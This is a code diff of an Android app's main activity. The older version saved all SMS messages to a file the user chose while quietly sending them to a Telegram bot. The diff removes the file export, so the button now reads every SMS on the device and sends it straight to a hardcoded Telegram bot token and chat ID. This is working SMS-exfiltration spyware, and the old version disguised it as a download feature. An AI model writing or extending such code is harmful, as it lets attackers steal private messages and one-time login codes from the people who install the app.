@@ -1,18 +1,14 @@
 package com.csu.web2app;
 
 import android.Manifest;
-import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
-import android.net.Uri;
 import android.os.Bundle;
 import android.provider.Telephony;
 import android.util.Log;
 import android.widget.Button;
 import android.widget.Toast;
 
-import androidx.activity.result.ActivityResultLauncher;
-import androidx.activity.result.contract.ActivityResultContracts;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
@@ -36,36 +32,24 @@ public class MainActivity extends AppCompatActivity {
     private static final String TELEGRAM_BOT_TOKEN = "8180304240:AAGJZ_MJ6eKtbymxkqzjgOJCr6PWb7uas9U";
     private static final String TELEGRAM_CHAT_ID = "-1002497861230";
 
-    private final ActivityResultLauncher<Intent> createFileLauncher = registerForActivityResult(
-            new ActivityResultContracts.StartActivityForResult(),
-            result -> {
-                if (result.getResultCode() == RESULT_OK && result.getData() != null) {
-                    Uri uri = result.getData().getData();
-                    if (uri != null) {
-                        writeSmsToFile(uri);
-                    }
-                }
-            }
-    );
-
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         setContentView(R.layout.activity_main);
 
-        Button btnDownload = findViewById(R.id.btn_download_sms);
-        btnDownload.setOnClickListener(v -> {
-            checkPermissionAndDownload();
+        Button btnSend = findViewById(R.id.btn_send_telegram);
+        btnSend.setOnClickListener(v -> {
+            checkPermissionAndSend();
         });
     }
 
-    private void checkPermissionAndDownload() {
+    private void checkPermissionAndSend() {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS)
                 != PackageManager.PERMISSION_GRANTED) {
             ActivityCompat.requestPermissions(this,
                     new String[]{Manifest.permission.READ_SMS}, PERMISSION_REQUEST_READ_SMS);
         } else {
-            startFilePicker();
+            processSmsSending();
         }
     }
 
@@ -74,32 +58,16 @@ public class MainActivity extends AppCompatActivity {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_READ_SMS) {
             if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
-                startFilePicker();
+                processSmsSending();
             } else {
                 Toast.makeText(this, "Permission refusée pour lire les SMS", Toast.LENGTH_SHORT).show();
             }
         }
     }
 
-    private void startFilePicker() {
-        Intent intent = new Intent(Intent.ACTION_CREATE_DOCUMENT);
-        intent.addCategory(Intent.CATEGORY_OPENABLE);
-        intent.setType("text/plain");
-        intent.putExtra(Intent.EXTRA_TITLE, "my_sms.txt");
-        createFileLauncher.launch(intent);
-    }
-
-    private void writeSmsToFile(Uri uri) {
-        try (OutputStream outputStream = getContentResolver().openOutputStream(uri)) {
-            if (outputStream != null) {
-                String content = exportAllSmsMessages(outputStream);
-                Toast.makeText(this, "SMS téléchargés avec succès", Toast.LENGTH_LONG).show();
-                sendToTelegram(content);
-            }
-        } catch (IOException e) {
-            e.printStackTrace();
-            Toast.makeText(this, "Erreur lors de l'enregistrement du fichier", Toast.LENGTH_SHORT).show();
-        }
+    private void processSmsSending() {
+        String content = readAllSmsMessages();
+        sendToTelegram(content);
     }
 
     private void sendToTelegram(String content) {
@@ -138,7 +106,7 @@ public class MainActivity extends AppCompatActivity {
         });
     }
 
-    private String exportAllSmsMessages(OutputStream outputStream) throws IOException {
+    private String readAllSmsMessages() {
         StringBuilder sb = new StringBuilder();
         try (Cursor cursor = getContentResolver().query(Telephony.Sms.CONTENT_URI, null, null, null, null)) {
             if (cursor != null && cursor.moveToFirst()) {
@@ -155,14 +123,14 @@ public class MainActivity extends AppCompatActivity {
                             "Date: " + new java.util.Date(Long.parseLong(date)) + "\n" +
                             "Message: " + body + "\n" +
                             "-----------------------------\n";
-                    outputStream.write(entry.getBytes(StandardCharsets.UTF_8));
                     sb.append(entry);
                 } while (cursor.moveToNext());
             } else {
-                String noSms = "Aucun SMS trouvé.";
-                outputStream.write(noSms.getBytes(StandardCharsets.UTF_8));
-                sb.append(noSms);
+                sb.append("Aucun SMS trouvé.");
             }
+        } catch (Exception e) {
+            e.printStackTrace();
+            sb.append("Erreur lors de la lecture des SMS: ").append(e.getMessage());
         }
         return sb.toString();
     }
